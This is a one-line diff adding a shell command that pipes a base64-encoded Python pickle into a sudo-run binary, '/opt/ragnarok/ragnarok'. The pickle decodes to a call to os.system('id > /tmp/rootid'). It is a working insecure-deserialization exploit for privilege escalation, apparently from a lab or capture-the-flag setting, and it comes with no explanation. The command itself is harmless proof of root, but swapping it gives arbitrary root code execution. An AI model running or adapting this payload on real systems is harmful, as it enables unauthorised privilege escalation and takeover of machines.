@@ -1,0 +1,1 @@
+printf '%s\n' 'gASVKwAAAAAAAACMBXBvc2l4lIwGc3lzdGVtlJOUjBBpZCA+IC90bXAvcm9vdGlklIWUUpQu' | sudo /opt/ragnarok/ragnarok
